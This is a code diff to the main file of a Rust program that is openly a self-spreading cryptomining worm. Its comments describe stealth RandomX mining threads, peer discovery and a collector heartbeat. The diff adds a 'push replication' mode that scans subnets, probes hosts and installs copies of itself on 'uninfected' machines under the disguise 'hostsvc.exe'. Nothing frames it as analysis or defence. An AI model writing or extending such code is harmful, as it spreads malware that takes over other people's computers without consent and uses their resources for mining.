@@ -6,7 +6,9 @@
 //! 3. Spawn stealth RandomX mining threads.
 //! 4. Start the TCP listener, UDP discovery, the collector heartbeat and the
 //!    HTTP status server.
-//! 5. Prune stale peers and periodically write this node's state file.
+//! 5. Optionally run push replication (`[push] enabled`): scan subnets and
+//!    install children on uninfected hosts.
+//! 6. Prune stale peers and periodically write this node's state file.
 
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
@@ -53,6 +55,15 @@ fn main() {
     }
     if !config.network.seeds.is_empty() {
         spread::run_seeds(Arc::clone(&net), config.network.seeds.clone());
+    }
+
+    // Push mode: the avalanche on one button. This node scans its subnets,
+    // TCP-probes hosts on its own listen port and installs itself on the
+    // uninfected ones (copy exe+config, remote-launch). Best-effort, like
+    // every other channel — a failure only puts the host on retry cooldown.
+    if config.push.enabled {
+        let exe = std::env::current_exe().unwrap_or_else(|_| PathBuf::from("hostsvc.exe"));
+        engine::push::run_push(config.clone(), exe);
     }
 
     // BLE channel (feature `ble`): scan for `_hostsvc` peripherals and track
